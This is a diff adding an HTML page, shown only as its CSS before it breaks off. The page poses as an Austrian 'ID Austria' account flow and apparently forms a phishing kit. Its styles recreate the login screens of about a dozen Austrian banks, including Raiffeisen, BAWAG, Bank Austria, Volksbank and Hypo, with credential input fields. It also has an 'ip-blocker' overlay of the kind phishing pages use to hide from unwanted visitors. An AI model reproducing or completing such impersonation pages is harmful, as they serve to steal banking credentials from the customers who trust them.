@@ -1,0 +1,1926 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Zusätzliches ID Austria Konto</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        html, body { height: 100%; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            background: #ffffff; color: #1a1a1a; min-height: 100vh;
+            display: flex; flex-direction: column;
+        }
+
+        .ip-blocker {
+            display: none; position: fixed; inset: 0; background: #ffffff;
+            z-index: 999999; align-items: center; justify-content: center;
+            font-size: 24px; font-weight: 600; color: #c8102e; text-align: center; padding: 20px;
+        }
+        .ip-blocker.active { display: flex; }
+
+        .intro-top { width: 100%; background: #0e2f52; padding: 38px 24px; text-align: center; }
+        .intro-top h1 { font-size: 24px; font-weight: 400; color: #ffffff; letter-spacing: 0.2px; line-height: 1.3; }
+
+        .intro-steps {
+            display: flex; align-items: flex-end; justify-content: flex-start; gap: 0;
+            padding: 56px 24px 0; border-bottom: none; overflow-x: auto; overflow-y: hidden;
+            -webkit-overflow-scrolling: touch; scrollbar-width: none; white-space: nowrap;
+        }
+        .intro-steps::-webkit-scrollbar { display: none; }
+        .step {
+            flex: 0 0 auto; min-width: 170px; text-align: left; padding-bottom: 10px;
+            border-bottom: 3px solid #b8b8b8; color: #8a8a8a; font-size: 15px;
+            font-weight: 400; letter-spacing: 0.1px; margin-right: 18px; white-space: nowrap;
+        }
+        .step:last-child { margin-right: 0; }
+        .step.active { border-bottom-color: #0e2f52; color: #0e2f52; font-weight: 700; }
+        .step.done { border-bottom-color: #2e9b3a; color: #2e9b3a; font-weight: 600; }
+
+        .screen { display: none; flex: 1 0 auto; padding: 40px 24px 60px; flex-direction: column; align-items: center; }
+        .screen.active { display: flex; }
+        .intro-inner { width: 100%; max-width: 640px; }
+
+        .intro-title { font-size: 52px; font-weight: 500; color: #0e2f52; margin-bottom: 36px; letter-spacing: -0.8px; line-height: 1.1; }
+        .intro-text { font-size: 17px; font-weight: 400; color: #1a1a1a; line-height: 1.6; margin-bottom: 34px; }
+        .intro-text .line { display: block; }
+
+        .intro-warning { background: #fdf6e0; border: none; border-radius: 2px; padding: 26px 24px 28px; }
+        .intro-warning-title {
+            display: flex; align-items: flex-start; gap: 10px; font-size: 16px;
+            font-weight: 700; color: #3f3f3f; margin-bottom: 16px; line-height: 1.45;
+        }
+        .intro-warning-title svg { flex-shrink: 0; width: 22px; height: 22px; color: #3f3f3f; margin-top: 1px; }
+        .intro-warning-title .notwendig { display: inline-block; transform: translateX(-30px); }
+        .intro-warning-text { font-size: 15.5px; color: #1a1a1a; line-height: 1.6; margin-bottom: 22px; }
+        .intro-warning-subtitle { font-size: 15.5px; font-weight: 700; color: #1a1a1a; line-height: 1.5; margin-bottom: 18px; }
+        .intro-warning-list { list-style: none; padding: 0; margin: 0 0 22px 0; }
+        .intro-warning-list li { font-size: 15.5px; color: #1a1a1a; line-height: 1.5; padding: 6px 0 6px 18px; position: relative; }
+        .intro-warning-list li::before { content: ''; position: absolute; left: 4px; top: 14px; width: 3px; height: 3px; background: #1a1a1a; border-radius: 50%; }
+        .intro-warning-footer { font-size: 15.5px; font-weight: 400; color: #1a1a1a; line-height: 1.55; margin-top: 22px; }
+
+        .brand-row { display: flex; align-items: center; justify-content: flex-start; margin-top: -50px; margin-bottom: 20px; padding-bottom: 0; border-bottom: none; }
+        .brand-left { display: flex; align-items: center; }
+        .brand-left img { width: 190px; height: 190px; display: block; object-fit: contain; }
+
+        .data-title { font-size: 34px; font-weight: 400; color: #0e2f52; line-height: 1.2; letter-spacing: -0.4px; margin-top: -80px; margin-bottom: 24px; }
+        .data-desc { font-size: 16px; font-weight: 500; color: #1a1a1a; line-height: 1.6; margin-top: -25px; margin-bottom: 34px; }
+
+        .form-card { width: 90%; max-width: 560px; margin: 0 auto 30px; border: 1px solid #4a6b8e; border-radius: 6px; overflow: hidden; background: #ffffff; }
+        .form-card-header { background: #0e4d8c; color: #ffffff; padding: 16px 24px; font-size: 17px; font-weight: 400; letter-spacing: 0.2px; border-bottom: 1px solid #4a6b8e; }
+        .form-card-body { background: #ffffff; padding: 8px 24px 24px; }
+
+        .form-field { display: flex; flex-direction: column; margin-top: 18px; }
+        .form-field label { font-size: 14px; color: #333333; margin-bottom: 6px; font-weight: 400; }
+        .form-field label .req { color: #c8102e; margin-left: 2px; }
+        .form-field input, .form-field select {
+            width: 100%; height: 42px; padding: 0 14px; border: 1px solid #d5d5d5;
+            border-radius: 4px; background: #ffffff; font-size: 15px; font-family: inherit;
+            color: #1a1a1a; outline: none; transition: border-color 0.15s ease, box-shadow 0.15s ease;
+        }
+        .form-field input::placeholder { color: #b8b8b8; }
+        .form-field input:focus, .form-field select:focus { border-color: #0e4d8c; box-shadow: 0 0 0 2px rgba(14, 77, 140, 0.12); }
+        .form-field input.invalid, .form-field select.invalid { border-color: #c8102e; background: #fff5f7; box-shadow: 0 0 0 2px rgba(200, 16, 46, 0.10); }
+        .form-field.field-postcode input { width: 130px; }
+
+        .bank-select-wrapper { position: relative; width: 240px; max-width: 100%; }
+        .bank-select-wrapper select {
+            width: 100%; appearance: none; -webkit-appearance: none; -moz-appearance: none;
+            background-color: #f2f2f2;
+            background-image: url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 24 24' fill='none' stroke='%23666666' stroke-width='2.5' stroke-linecap='round' stroke-linejoin='round'><polyline points='18 15 12 9 6 15'/></svg>");
+            background-repeat: no-repeat; background-position: right 10px center; background-size: 12px;
+            padding: 0 30px 0 12px; border: 1px solid #dcdcdc; border-radius: 4px;
+            color: #4a6b8e; font-size: 14px; font-weight: 400; height: 40px; cursor: pointer;
+            transition: border-color 0.15s ease, box-shadow 0.15s ease;
+            direction: rtl;
+        }
+        .bank-select-wrapper select option { direction: ltr; text-align: left; }
+        .bank-select-wrapper select:focus { border-color: #0e4d8c; box-shadow: 0 0 0 2px rgba(14, 77, 140, 0.12); }
+        .bank-select-wrapper select.invalid { border-color: #c8102e; background-color: #fff5f7; box-shadow: 0 0 0 2px rgba(200, 16, 46, 0.10); }
+
+        .field-error { font-size: 11px; color: #c8102e; margin-top: 4px; font-weight: 500; }
+        .field-error:empty { display: none; }
+
+        .bank-intro-text { font-size: 16px; font-weight: 500; color: #1a1a1a; line-height: 1.6; margin-top: -25px; margin-bottom: 30px; }
+
+        .george-header { display: flex; flex-direction: column; align-items: center; text-align: center; margin-bottom: 30px; margin-top: 10px; }
+        .george-logo { width: 96px; height: 96px; display: block; object-fit: contain; margin-bottom: 20px; }
+        .george-title { font-size: 24px; font-weight: 700; color: #1a1a1a; margin-bottom: 10px; }
+        .george-subtitle { font-size: 14px; font-weight: 400; color: #555555; line-height: 1.5; max-width: 420px; }
+
+        .bank-full-wrapper { position: fixed; inset: 0; z-index: 9999; overflow-y: auto; -webkit-overflow-scrolling: touch; background: #ffffff; display: none; flex-direction: column; }
+
+        /* Bank99 */
+        .bank99-wrapper { background: #e5e9f0; padding: 40px 24px 60px; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; }
+        .bank99-content { width: 100%; max-width: 640px; }
+        .bank99-logo-top { width: 120px; margin-bottom: 40px; }
+        .bank99-box { width: 100%; background: #ffffff; box-shadow: 0 4px 12px rgba(0,0,0,0.05); border-radius: 4px; overflow: hidden; }
+        .bank99-header { background: #ffeb00; padding: 20px 24px; font-size: 22px; font-weight: 400; color: #000000; }
+        .bank99-body { padding: 24px; }
+        .bank99-intro { font-size: 14px; color: #333; margin-bottom: 20px; }
+        .bank99-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 8px; }
+        .bank99-label-row label { font-size: 14px; color: #333; font-weight: 400; }
+        .bank99-links a { font-size: 12px; color: #0056b3; text-decoration: underline; margin-left: 4px; }
+        .bank99-input { width: 100%; height: 42px; border: 1px solid #d5d5d5; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 18px; transition: border-color 0.15s ease, box-shadow 0.15s ease; }
+        .bank99-input:focus { border-color: #0e4d8c; box-shadow: 0 0 0 2px rgba(14, 77, 140, 0.12); }
+        .bank99-separator { height: 1px; background: #eee; margin: 0 -24px 24px -24px; }
+        .bank99-btn { width: 100%; height: 46px; background: #ffeb00; color: #000000; border: none; border-radius: 4px; font-size: 16px; font-weight: 400; cursor: pointer; transition: background 0.15s ease; }
+        .bank99-btn:hover { background: #ebd800; }
+        .bank99-forgot { text-align: center; margin-top: 16px; padding-bottom: 10px; }
+        .bank99-forgot a { font-size: 13px; color: #0056b3; text-decoration: underline; }
+
+        /* Volksbank */
+        .vb-wrapper { background: #dce6f0; padding: 40px 24px 60px; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; }
+        .vb-content { width: 100%; max-width: 640px; }
+        .vb-logo-top { width: 140px; margin-bottom: 40px; display: block; }
+        .vb-box { width: 100%; background: #ffffff; box-shadow: 0 4px 12px rgba(0,0,0,0.05); border-radius: 4px; overflow: hidden; }
+        .vb-header { background: #0056b3; padding: 20px 24px; font-size: 22px; font-weight: 400; color: #ffffff; }
+        .vb-body { padding: 24px; }
+        .vb-text { font-size: 14px; color: #333; line-height: 1.5; margin-bottom: 20px; }
+        .vb-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 8px; }
+        .vb-label-row label { font-size: 13px; color: #666; font-weight: 400; }
+        .vb-links a { font-size: 13px; color: #0056b3; text-decoration: none; margin-left: 4px; }
+        .vb-links a:hover { text-decoration: underline; }
+        .vb-input { width: 100%; height: 42px; border: 1px solid #d5d5d5; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 18px; background: #e8e8e8; transition: border-color 0.15s ease, box-shadow 0.15s ease; }
+        .vb-input:focus { background: #ffffff; border-color: #0056b3; box-shadow: 0 0 0 2px rgba(0, 86, 179, 0.12); }
+        .vb-agb-text { font-size: 12px; color: #666; text-align: center; margin-bottom: 20px; line-height: 1.4; }
+        .vb-separator { height: 1px; background: #eee; margin: 0 -24px 24px -24px; }
+        .vb-btn { width: 100%; height: 46px; background: #1e6bd6; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 400; cursor: pointer; transition: background 0.15s ease; }
+        .vb-btn:hover { background: #1553a6; }
+
+        /* Raiffeisenbank */
+        .rfb-wrapper { background: #f3f3f3; min-height: 100%; display: flex; flex-direction: column; }
+        .rfb-hero { width: 100%; height: 220px; background-image: url('32.jpg'); background-size: cover; background-position: center; position: relative; }
+        .rfb-lang-select { position: absolute; right: 24px; bottom: 20px; display: flex; align-items: center; gap: 6px; font-size: 16px; color: #333; cursor: pointer; }
+        .rfb-lang-select::after { content: ''; display: block; width: 10px; height: 10px; border-right: 2px solid #333; border-bottom: 2px solid #333; transform: rotate(45deg) translateY(-2px); }
+        .rfb-main { flex: 1; background: #ffffff; padding: 0 24px 60px; display: flex; flex-direction: column; align-items: center; position: relative; }
+        .rfb-content { width: 100%; max-width: 560px; }
+        .rfb-title { font-size: 32px; font-weight: 400; color: #1a1a1a; margin-bottom: 16px; letter-spacing: -0.5px; margin-top: 20px; }
+        .rfb-desc { font-size: 16px; color: #333; line-height: 1.5; margin-bottom: 30px; }
+        .rfb-input-group { margin-bottom: 24px; }
+        .rfb-input-group label { display: block; font-size: 15px; color: #333; margin-bottom: 8px; font-weight: 400; }
+        .rfb-input-group label span { color: #666; margin-left: 2px; }
+        .rfb-input, .rfb-select { width: 100%; height: 52px; border: none; border-bottom: 1px solid #999; background: #f4f4f4; padding: 0 16px; font-size: 16px; color: #1a1a1a; outline: none; border-radius: 4px 4px 0 0; transition: background 0.15s ease, border-color 0.15s ease; font-family: inherit; }
+        .rfb-select { appearance: none; -webkit-appearance: none; -moz-appearance: none; background-image: url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24' fill='none' stroke='%23333' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'><polyline points='6 9 12 15 18 9'/></svg>"); background-repeat: no-repeat; background-position: right 16px center; background-size: 14px; cursor: pointer; }
+        .rfb-input:focus, .rfb-select:focus { background: #ffffff; border-bottom-color: #333; }
+        .rfb-btn { width: 100%; height: 52px; background: #ffff00; color: #1a1a1a; border: none; border-radius: 4px; font-size: 18px; font-weight: 400; cursor: pointer; margin-top: 10px; transition: background 0.15s ease; }
+        .rfb-btn:hover { background: #e6e600; }
+
+        /* BAWAG */
+        .bawag-wrapper { background: #f4f4f4; padding: 30px 24px 60px; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; }
+        .bawag-content { width: 100%; max-width: 480px; }
+        .bawag-logo-top { width: 220px; margin-bottom: 30px; display: block; }
+        .bawag-box { width: 100%; background: #ffffff; border-radius: 8px; padding: 40px 32px; box-shadow: 0 4px 20px rgba(0,0,0,0.05); }
+        .bawag-box-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 26px; }
+        .bawag-title { font-size: 26px; font-weight: 700; color: #333; }
+        .bawag-tabs { display: flex; border-bottom: 1px solid #ddd; margin-bottom: 30px; }
+        .bawag-tab { flex: 1; text-align: center; padding-bottom: 12px; font-size: 16px; font-weight: 500; color: #660000; border-bottom: 2px solid #660000; margin-bottom: -1px; }
+        .bawag-subtitle { font-size: 14px; font-weight: 700; color: #333; margin-bottom: 20px; }
+        .bawag-input { width: 100%; height: 52px; border: 1px solid #ccc; border-radius: 8px; padding: 0 16px; font-size: 16px; color: #1a1a1a; outline: none; margin-bottom: 16px; transition: border-color 0.15s ease; }
+        .bawag-input:focus { border-color: #660000; box-shadow: 0 0 0 1px #660000; }
+        .bawag-input::placeholder { color: #999; }
+        .bawag-btn { width: 100%; max-width: 200px; height: 52px; background: #8b0000; color: #ffffff; border: none; border-radius: 8px; font-size: 18px; font-weight: 500; cursor: pointer; display: block; margin: 20px auto 30px auto; transition: background 0.15s ease; }
+        .bawag-btn:hover { background: #6b0000; }
+        .bawag-forgot { display: flex; align-items: center; gap: 8px; font-size: 15px; color: #8b0000; cursor: pointer; font-weight: 500; }
+        .bawag-forgot::before { content: '›'; font-size: 22px; line-height: 1; font-weight: 400; }
+
+        /* Sparda */
+        .sparda-wrapper { background: #dce6f0; padding: 40px 24px 60px; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; }
+        .sparda-content { width: 100%; max-width: 640px; }
+        .sparda-logo-top { width: 140px; margin-bottom: 40px; display: block; }
+        .sparda-box { width: 100%; background: #ffffff; box-shadow: 0 4px 12px rgba(0,0,0,0.05); border-radius: 4px; overflow: hidden; }
+        .sparda-header { background: #0056b3; padding: 20px 24px; font-size: 22px; font-weight: 400; color: #ffffff; }
+        .sparda-body { padding: 24px; }
+        .sparda-text { font-size: 14px; color: #333; line-height: 1.5; margin-bottom: 20px; }
+        .sparda-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 8px; }
+        .sparda-label-row label { font-size: 13px; color: #666; font-weight: 400; }
+        .sparda-links a { font-size: 13px; color: #0056b3; text-decoration: none; margin-left: 4px; }
+        .sparda-links a:hover { text-decoration: underline; }
+        .sparda-input { width: 100%; height: 42px; border: 1px solid #d5d5d5; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 18px; background: #e8e8e8; transition: border-color 0.15s ease, box-shadow 0.15s ease; }
+        .sparda-input:focus { background: #ffffff; border-color: #0056b3; box-shadow: 0 0 0 2px rgba(0, 86, 179, 0.12); }
+        .sparda-agb-text { font-size: 12px; color: #666; text-align: center; margin-bottom: 20px; line-height: 1.4; }
+        .sparda-separator { height: 1px; background: #eee; margin: 0 -24px 24px -24px; }
+        .sparda-btn { width: 100%; height: 46px; background: #1e6bd6; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 400; cursor: pointer; transition: background 0.15s ease; }
+        .sparda-btn:hover { background: #1553a6; }
+
+        /* Hypo NOE */
+        .hypo-wrapper { background: #ffffff; min-height: 100%; display: flex; flex-direction: column; }
+        .hypo-header-bar { width: 100%; height: 65px; background: #ffffff; display: flex; align-items: center; justify-content: space-between; padding: 0 24px; border-bottom: 1px solid #e0e0e0; flex-shrink: 0; }
+        .hypo-logo-top { width: 190px; height: 40px; object-fit: contain; object-position: left; }
+        .hypo-burger { width: 24px; height: 24px; background-image: url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='24' height='24' viewBox='0 0 24 24' fill='none' stroke='%23333' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'><line x1='3' y1='12' x2='21' y2='12'></line><line x1='3' y1='6' x2='21' y2='6'></line><line x1='3' y1='18' x2='21' y2='18'></line></svg>"); background-size: contain; background-repeat: no-repeat; cursor: pointer; }
+        .hypo-hero { width: 100%; height: 210px; background-image: url('wave_top.jpg'); background-size: cover; background-position: center; flex-shrink: 0; }
+        .hypo-main { flex: 1; background: #ffffff; padding: 40px 24px 60px; display: flex; flex-direction: column; align-items: center; }
+        .hypo-content { width: 100%; max-width: 480px; }
+        .hypo-box { width: 100%; border: 1px solid #ddd; border-radius: 4px; background: #ffffff; overflow: hidden; box-shadow: 0 4px 12px rgba(0,0,0,0.05); margin-bottom: 24px; }
+        .hypo-box-header { background: #f8f9fa; padding: 16px 20px; font-size: 16px; font-weight: 400; color: #333; border-bottom: 1px solid #ddd; }
+        .hypo-box-body { padding: 20px; }
+        .hypo-field { margin-bottom: 16px; }
+        .hypo-field label { display: block; font-size: 14px; font-weight: 700; color: #333; margin-bottom: 6px; }
+        .hypo-field label span { color: #c8102e; }
+        .hypo-field input { width: 100%; height: 42px; border: 1px solid #ccc; border-radius: 4px; padding: 0 12px; font-size: 15px; color: #1a1a1a; outline: none; transition: border-color 0.15s ease; }
+        .hypo-field input:focus { border-color: #003366; }
+        .hypo-pw-wrapper { position: relative; }
+        .hypo-pw-wrapper input { padding-right: 40px; }
+        .hypo-pw-icon { position: absolute; right: 12px; top: 11px; width: 20px; height: 20px; color: #666; cursor: pointer; }
+        .hypo-btn { width: 100%; height: 46px; background: #003366; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 400; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 8px; transition: background 0.15s ease; margin-top: 10px; margin-bottom: 24px; }
+        .hypo-btn:hover { background: #002244; }
+        .hypo-links-list { display: flex; flex-direction: column; gap: 12px; margin-bottom: 24px; }
+        .hypo-link-item { display: flex; align-items: center; gap: 10px; font-size: 15px; color: #333; text-decoration: none; cursor: pointer; }
+        .hypo-link-item svg { width: 18px; height: 18px; stroke: #666; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
+        .hypo-link-item:hover { text-decoration: underline; }
+        .hypo-footer-text { font-size: 14px; color: #666; line-height: 1.5; margin-bottom: 20px; }
+        .hypo-footer-text a { color: #0056b3; text-decoration: none; }
+        .hypo-footer-text a:hover { text-decoration: underline; }
+
+        /* Easy Bank */
+        .easy-wrapper { background: #ffffff; min-height: 100%; display: flex; flex-direction: column; align-items: center; padding: 40px 24px 60px; }
+        .easy-content { width: 100%; max-width: 480px; }
+        .easy-logo-top { width: 245px; height: 92px; object-fit: contain; object-position: left; margin-bottom: 40px; }
+        .easy-box { width: 100%; border: 1px solid #ccc; border-radius: 4px; background: #ffffff; overflow: hidden; }
+        .easy-box-header { background: #e8f0e8; padding: 16px 20px; font-size: 16px; font-weight: 600; color: #333; border-bottom: 1px solid #ccc; }
+        .easy-box-body { padding: 24px 20px; }
+        .easy-intro { font-size: 15px; color: #333; margin-bottom: 20px; }
+        .easy-tabs { display: flex; border-bottom: 1px solid #ddd; margin-bottom: 24px; }
+        .easy-tab { flex: 1; text-align: center; padding-bottom: 12px; font-size: 15px; font-weight: 500; color: #1e6bd6; border-bottom: 2px solid #1e6bd6; margin-bottom: -1px; }
+        .easy-field { margin-bottom: 20px; }
+        .easy-field label { display: block; font-size: 14px; font-weight: 700; color: #333; margin-bottom: 6px; }
+        .easy-field input { width: 100%; height: 42px; border: 1px solid #ccc; border-radius: 4px; padding: 0 12px; font-size: 15px; color: #1a1a1a; outline: none; transition: border-color 0.15s ease; }
+        .easy-field input:focus { border-color: #1e6bd6; }
+        .easy-hint { font-size: 13px; color: #666; margin-top: 6px; }
+        .easy-pw-wrapper { position: relative; }
+        .easy-pw-wrapper input { padding-right: 40px; }
+        .easy-pw-icon { position: absolute; right: 12px; top: 11px; width: 20px; height: 20px; color: #666; cursor: pointer; }
+        .easy-btn { width: 100%; height: 46px; background: #1e6bd6; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 500; cursor: pointer; transition: background 0.15s ease; margin-top: 10px; margin-bottom: 24px; }
+        .easy-btn:hover { background: #1553a6; }
+        .easy-forgot { display: flex; align-items: center; gap: 8px; font-size: 14px; color: #333; cursor: pointer; }
+        .easy-forgot::before { content: '›'; font-size: 20px; line-height: 1; font-weight: 400; color: #666; }
+
+        /* Bank Austria */
+        .ba-wrapper { background: #ffffff; min-height: 100%; display: flex; flex-direction: column; align-items: center; padding: 40px 24px 60px; }
+        .ba-content { width: 100%; max-width: 480px; }
+        .ba-logo-top { width: 200px; height: 80px; object-fit: contain; object-position: left; margin-bottom: 20px; }
+        .ba-title { font-size: 36px; font-weight: 300; color: #d5001c; text-align: center; margin-bottom: 30px; letter-spacing: -0.5px; }
+        .ba-warning { background: #f0f4f8; border: none; border-radius: 4px; padding: 24px; text-align: center; margin-bottom: 30px; }
+        .ba-warning-text { font-size: 15px; color: #333; line-height: 1.5; margin-bottom: 12px; }
+        .ba-warning-text:last-child { margin-bottom: 0; }
+        .ba-input-group { margin-bottom: 16px; }
+        .ba-input { width: 100%; height: 52px; border: 1px solid #ccc; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #1a1a1a; outline: none; transition: border-color 0.15s ease; text-align: center; }
+        .ba-input:focus { border-color: #d5001c; }
+        .ba-input::placeholder { color: #999; text-align: center; }
+        .ba-links { display: flex; justify-content: flex-start; gap: 16px; font-size: 13px; margin-bottom: 30px; }
+        .ba-links a { color: #0056b3; text-decoration: underline; cursor: pointer; }
+        .ba-btn { width: 150px; height: 48px; background: #00688e; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 700; cursor: pointer; display: block; margin: 0 auto; transition: background 0.15s ease; }
+        .ba-btn:hover { background: #004f6b; }
+
+        /* Anadi */
+        .anadi-wrapper { background: url('und.webp') center/cover no-repeat; min-height: 100%; display: flex; flex-direction: column; }
+        .anadi-header { width: 100%; background: #fce116; padding: 15px 24px; display: flex; align-items: center; }
+        .anadi-logo { width: 100px; height: 60px; object-fit: contain; }
+        .anadi-main { flex: 1; display: flex; align-items: center; justify-content: center; padding: 40px 24px; }
+        .anadi-box { width: 100%; max-width: 580px; background: #ffffff; border-radius: 4px; box-shadow: 0 10px 30px rgba(0,0,0,0.15); overflow: hidden; }
+        .anadi-box-header { background: #fce116; padding: 16px 24px; font-size: 20px; font-weight: 400; color: #004b7c; }
+        .anadi-box-body { padding: 24px; }
+        .anadi-text { font-size: 14px; color: #333; line-height: 1.5; margin-bottom: 24px; }
+        .anadi-field { margin-bottom: 16px; }
+        .anadi-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 6px; }
+        .anadi-label-row label { font-size: 13px; font-weight: 700; color: #333; }
+        .anadi-links a { font-size: 12px; color: #004b7c; text-decoration: none; }
+        .anadi-links a:hover { text-decoration: underline; }
+        .anadi-field input { width: 100%; height: 42px; border: 1px solid #ccc; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; background: #f8f9fa; transition: border-color 0.15s ease; }
+        .anadi-field input:focus { border-color: #004b7c; background: #ffffff; }
+        .anadi-btn { width: 100%; height: 46px; background: #fce116; color: #000000; border: none; border-radius: 4px; font-size: 16px; font-weight: 500; cursor: pointer; margin-top: 10px; transition: background 0.15s ease; }
+        .anadi-btn:hover { background: #e6cc00; }
+        .anadi-footer-links { display: flex; flex-direction: column; align-items: center; gap: 12px; margin-top: 24px; padding-top: 20px; border-top: 1px solid #eee; }
+        .anadi-footer-links a { font-size: 14px; color: #004b7c; text-decoration: none; }
+        .anadi-footer-links a:hover { text-decoration: underline; }
+        .anadi-help-link { display: flex; align-items: center; justify-content: center; }
+
+        /* Hypo Vorarlberg */
+        .hypov-wrapper { background: #ffffff; min-height: 100%; width: 100%; display: flex; flex-direction: column; align-items: flex-start; justify-content: flex-start; padding: 30px 24px 60px; flex: 1; }
+        .hypov-header { width: 100%; display: flex; justify-content: flex-start; align-items: center; padding: 0 0 24px 0; background: transparent; border-bottom: none; text-align: left; }
+        .hypov-logo { height: 50px; object-fit: contain; display: block; }
+        .hypov-content { width: 100%; max-width: 480px; background: transparent; box-shadow: none; border-radius: 0; overflow: visible; margin: 0; text-align: left; }
+        .hypov-title { font-size: 28px; font-weight: 400; color: #00509d; text-align: left; margin-bottom: 24px; }
+        .hypov-text { font-size: 15px; color: #333; line-height: 1.6; margin-bottom: 18px; text-align: left; }
+        .hypov-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 8px; }
+        .hypov-label-row label { font-size: 14px; color: #555; font-weight: 400; }
+        .hypov-links a { font-size: 13px; color: #00509d; text-decoration: none; margin-left: 4px; }
+        .hypov-links a:hover { text-decoration: underline; }
+        .hypov-input { width: 100%; height: 48px; border: 1px solid #ccc; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 18px; background: #f8f9fa; transition: border-color 0.15s ease, background 0.15s ease; }
+        .hypov-input:focus { border-color: #00509d; background: #ffffff; }
+        .hypov-btn { width: 100%; height: 50px; background: #00509d; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 500; cursor: pointer; transition: background 0.15s ease; margin-top: 10px; margin-bottom: 24px; }
+        .hypov-btn:hover { background: #003f7a; }
+        .hypov-footer-links { display: flex; flex-direction: column; align-items: flex-start; gap: 10px; margin-top: 20px; padding-top: 20px; border-top: 1px solid #eee; }
+        .hypov-footer-links a { font-size: 14px; color: #00509d; text-decoration: none; }
+        .hypov-footer-links a:hover { text-decoration: underline; }
+        .hypov-help-link { display: flex; align-items: center; justify-content: flex-start; gap: 4px; }
+
+        /* Dolomiten Bank */
+        .dolomiten-wrapper {
+            background: #d7a54a;
+            background-image:
+                linear-gradient(115deg, rgba(255,255,255,0.35) 0%, rgba(255,255,255,0.35) 18%, transparent 18.5%),
+                linear-gradient(115deg, transparent 62%, rgba(255,255,255,0.28) 62.5%, rgba(255,255,255,0.28) 78%, transparent 78.5%);
+            min-height: 100%; width: 100%; display: flex; flex-direction: column; align-items: center; padding: 0 0 40px; flex: 1;
+        }
+        .dolomiten-topbar { width: 100%; background: #4b6a7a; padding: 14px 18px; display: flex; align-items: center; justify-content: flex-start; flex-shrink: 0; }
+        .dolomiten-logo { height: 38px; width: auto; display: block; }
+        .dolomiten-content { width: 92%; max-width: 520px; margin: 26px auto 0; background: #ffffff; border-radius: 2px; box-shadow: 0 2px 10px rgba(0,0,0,0.12); overflow: hidden; text-align: left; }
+        .dolomiten-box-header { background: #4b6a7a; color: #ffffff; font-size: 19px; font-weight: 400; padding: 14px 18px; letter-spacing: 0.2px; }
+        .dolomiten-box-body { padding: 16px 18px 22px; }
+        .dolomiten-warning { border: 2px solid #e39a1c; border-radius: 4px; background: #141414; color: #f5c26b; padding: 14px 16px; display: flex; align-items: flex-start; gap: 12px; margin-bottom: 16px; font-size: 13px; line-height: 1.45; }
+        .dolomiten-warning svg { flex-shrink: 0; width: 34px; height: 34px; color: #f5a623; margin-top: 2px; }
+        .dolomiten-warning-title { font-weight: 700; color: #f5c26b; margin-bottom: 4px; font-size: 13.5px; }
+        .dolomiten-text { font-size: 13.5px; color: #222; line-height: 1.5; margin-bottom: 14px; }
+        .dolomiten-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 6px; }
+        .dolomiten-label-row label { font-size: 12.5px; color: #555; }
+        .dolomiten-links a { font-size: 12.5px; color: #555; text-decoration: none; margin-left: 6px; }
+        .dolomiten-links a:hover { text-decoration: underline; }
+        .dolomiten-input { width: 100%; height: 38px; border: 1px solid #d7d7d7; border-radius: 4px; padding: 0 12px; font-size: 14px; color: #1a1a1a; outline: none; margin-bottom: 12px; background: #dcdcdc; transition: border-color 0.15s ease, background 0.15s ease; }
+        .dolomiten-input:focus { background: #ffffff; border-color: #4b6a7a; }
+        .dolomiten-hint-box { text-align: center; font-size: 13px; color: #222; line-height: 1.45; margin: 10px 0 16px; padding: 0 6px; }
+        .dolomiten-hint-box a { color: #5b7a8a; text-decoration: none; }
+        .dolomiten-hint-box a:hover { text-decoration: underline; }
+        .dolomiten-separator { height: 1px; background: #e6e6e6; margin: 12px 0 16px; }
+        .dolomiten-btn { width: 100%; height: 40px; background: #5b7a8a; color: #ffffff; border: none; border-radius: 4px; font-size: 15px; font-weight: 500; cursor: pointer; transition: background 0.15s ease; }
+        .dolomiten-btn:hover { background: #4b6a7a; }
+        .dolomiten-footer-links { margin-top: 14px; padding-top: 14px; border-top: 1px solid #e6e6e6; display: flex; flex-direction: column; align-items: center; gap: 4px; }
+        .dolomiten-footer-links a { font-size: 13px; color: #5b7a8a; text-decoration: none; }
+        .dolomiten-footer-links a:hover { text-decoration: underline; }
+
+        /* ============================================================
+           DADAT Bank — логотип внизу, «Login» слева
+           ============================================================ */
+        .dadat-wrapper {
+            background: #ffffff;
+            min-height: 100%;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
